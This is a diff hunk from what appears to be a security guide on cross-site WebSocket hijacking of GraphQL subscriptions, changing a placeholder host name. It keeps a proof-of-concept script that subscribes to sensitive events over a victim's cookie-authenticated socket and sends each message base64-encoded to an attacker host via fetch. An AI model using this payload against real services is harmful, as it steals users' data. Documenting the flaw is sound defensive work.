@@ -409,7 +409,7 @@ If the WebSocket endpoint relies on cookies and does not validate the Origin hea
     ws.send(JSON.stringify({id:"1",type:"subscribe",
       payload:{query:"subscription { sensitiveEvent { data } }"}}));
   };
-  ws.onmessage = function(e) { fetch("https://attacker.com/c?d="+btoa(e.data)); };
+  ws.onmessage = function(e) { fetch("https://attacker.example/c?d="+btoa(e.data)); };
 </script>
 ```
 
